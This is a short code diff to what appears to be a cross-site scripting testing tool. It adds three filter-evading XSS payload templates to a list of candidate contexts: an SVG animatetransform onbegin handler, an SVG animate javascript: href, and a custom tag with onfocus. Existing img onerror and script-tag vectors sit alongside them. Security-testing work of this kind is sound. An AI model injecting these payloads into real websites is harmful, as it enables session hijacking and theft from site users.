@@ -83,8 +83,21 @@ STORED = Context(
     "stored",
     ["<><img src=1 onerror={js}>", "<><svg onload={js}>", "<><script>{js}</script>"],
 )
+SVG_ONBEGIN = Context(
+    "svg-onbegin",
+    ["<svg><animatetransform onbegin={js}>"],
+)
+SVG_ANIMATE = Context(
+    "svg-animate",
+    ["<svg><a><animate attributeName=href values=javascript:{js} /><text x=20 y=20>Click me</text></a></svg>"],
+)
+CUSTOM_TAG = Context(
+    "custom-tag",
+    ["<xss id=x onfocus={js} tabindex=1>"],
+)
 
-CANDIDATES = [HTML_TEXT, HREF, ATTRIBUTE, SELECT, SCRIPT_STRING, ANGULAR, EVAL, STORED]
+CANDIDATES = [HTML_TEXT, HREF, ATTRIBUTE, SELECT, SCRIPT_STRING, ANGULAR, EVAL, STORED,
+              SVG_ONBEGIN, SVG_ANIMATE, CUSTOM_TAG]
 
 
 def ranked(dom: str) -> list[Context]:
